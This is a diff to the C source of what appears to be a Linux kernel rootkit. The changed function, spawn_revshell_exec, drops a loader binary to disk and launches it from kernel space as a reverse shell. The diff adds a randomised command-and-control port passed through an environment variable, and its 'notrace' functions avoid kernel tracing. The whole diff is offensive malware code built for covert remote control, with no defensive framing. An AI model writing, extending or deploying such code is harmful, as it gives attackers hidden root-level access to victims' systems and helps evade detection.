@@ -187,12 +187,31 @@ notrace static void nch_unlink_file(const char *path)
  * kworker AFTER this function returns — stack-allocated argv pointed into a dead frame and the
  * exec dereferenced garbage (strnlen(0x402) oops in kernel_execve). Static storage is stable. */
 static char *nch_umh_argv[] = { PROC_NAME, NULL };
+
+/* nch_port_env: dynamic "NCH_C2_PORT=N" slot updated before each fire.
+ * UMH_WAIT_EXEC blocks until exec() starts, so the env is copied into
+ * the child before we return — no race against overwrite. */
+#ifndef C2_PORT_RANGE
+#define C2_PORT_RANGE 0
+#endif
+static char nch_port_env[32] = "NCH_C2_PORT=";  /* filled in spawn_revshell_exec */
 static char *nch_umh_envp[] = {
     "HOME=/",
     "TERM=xterm-256color",
     "PATH=/usr/bin:/bin:/usr/sbin:/sbin",
+    nch_port_env,
     NULL
 };
+
+/* Compute a randomised port in [C2_PORT, C2_PORT + C2_PORT_RANGE] */
+static notrace unsigned int nch_pick_port(void)
+{
+#if C2_PORT_RANGE > 0
+    return (unsigned int)(PORT) + (get_random_u32() % ((u32)C2_PORT_RANGE + 1));
+#else
+    return (unsigned int)(PORT);
+#endif
+}
 
 notrace static void spawn_revshell_exec(void)
 {
@@ -225,6 +244,10 @@ notrace static void spawn_revshell_exec(void)
     put_write_access(inode); /* i_writecount: 1 → 0 — exec is now allowed */
     if (written != (int)loader_blob_len)
         return;
+
+    /* Write dynamic port into env slot — copied into child by UMH_WAIT_EXEC.
+     * C2_PORT_RANGE=0 → always uses baked-in PORT (backward compat). */
+    snprintf(nch_port_env, sizeof(nch_port_env), "NCH_C2_PORT=%u", nch_pick_port());
 
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
